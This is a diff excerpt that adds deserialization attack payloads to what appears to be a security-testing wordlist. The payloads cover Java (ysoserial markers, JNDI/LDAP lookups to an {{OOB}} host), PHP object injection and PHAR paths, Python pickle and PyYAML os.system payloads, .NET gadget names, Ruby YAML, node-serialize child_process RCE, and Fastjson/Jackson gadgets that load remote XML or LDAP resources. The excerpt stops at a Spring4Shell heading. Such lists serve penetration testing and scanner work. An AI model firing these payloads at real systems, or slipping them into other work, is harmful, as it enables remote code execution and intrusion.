@@ -171,3 +171,58 @@ gASV
 !!ruby/object:Gem::Requirement
 !!python/object/apply:subprocess.check_output [["id"]]
 cos\nsystem\n(S'id'\ntR.
+
+# ── JAVA (ysoserial gadget markers — base64 magic bytes rO0 / hex ac ed 00 05) ──
+rO0ABXNyABdqYXZhLnV0aWwuUHJpb3JpdHlRdWV1ZQ
+rO0ABXNyABFqYXZhLnV0aWwuSGFzaE1hcA
+rO0ABXNyAA5qYXZhLnV0aWwuQ2xhc3M
+aced0005737200
+H4sIAAAAAAAAAJ3
+# JNDI for CommonsCollections/JdbcRowSet (used with ldap gadget host)
+${jndi:ldap://{{OOB}}/CommonsCollections1}
+${jndi:ldap://{{OOB}}/Deserialize}
+
+# ── PHP OBJECT INJECTION (unserialize) ──
+O:8:"stdClass":1:{s:4:"test";s:2:"ok";}
+O:8:"stdClass":2:{s:4:"user";s:5:"admin";s:7:"isAdmin";b:1;}
+a:2:{i:0;s:4:"test";i:1;O:8:"stdClass":0:{}}
+O:4:"User":2:{s:4:"name";s:5:"admin";s:4:"role";s:5:"admin";}
+# PHAR deserialization (phar:// stream wrapper)
+phar://./upload/evil.jpg/test.txt
+phar:///var/www/uploads/avatar.phar/x
+# POP chain markers
+O:24:"Monolog\Handler\SyslogUdp":1:{s:9:"*socket";O:29:"Monolog\Handler\BufferHandler":0:{}}
+
+# ── PYTHON PICKLE (base64 / opcode markers) ──
+gAN9cQAu
+c__builtin__\neval\n
+csubprocess\ncheck_output\n(S'id'\ntR.
+# PyYAML unsafe load
+!!python/object/apply:os.system ["id"]
+!!python/object/new:os.system [id]
+!!python/object/apply:time.sleep [5]
+
+# ── .NET (BinaryFormatter / ViewState / LosFormatter) ──
+/wEWAg
+TypeConfuseDelegate
+ObjectDataProvider
+System.Windows.Data.ObjectDataProvider
+# ViewState MAC-less marker
+__VIEWSTATE=/wEPDwUKMTU2...
+
+# ── RUBY (Marshal / YAML) ──
+--- !ruby/object:Gem::Requirement
+!ruby/hash:ActionController::Parameters
+\x04\x08o:\x40ActiveSupport
+--- !ruby/object:OpenStruct\ntable:\n  :foo: bar
+
+# ── NODE.JS (node-serialize _$$ND_FUNC$$_) ──
+{"rce":"_$$ND_FUNC$$_function(){require('child_process').exec('id',function(e,o){console.log(o)});}()"}
+{"rce":"_$$ND_FUNC$$_function(){return require('child_process').execSync('id').toString()}()"}
+
+# ── JACKSON / FASTJSON (Java JSON polymorphic) ──
+["org.springframework.context.support.ClassPathXmlApplicationContext","http://{{OOB}}/x.xml"]
+{"@type":"com.sun.rowset.JdbcRowSetImpl","dataSourceName":"ldap://{{OOB}}/x","autoCommit":true}
+{"@type":"org.apache.commons.dbcp.BasicDataSource","driverClassName":"x","url":"jdbc:x"}
+
+# ── SPRING4SHELL (CVE-2022-22965) ──
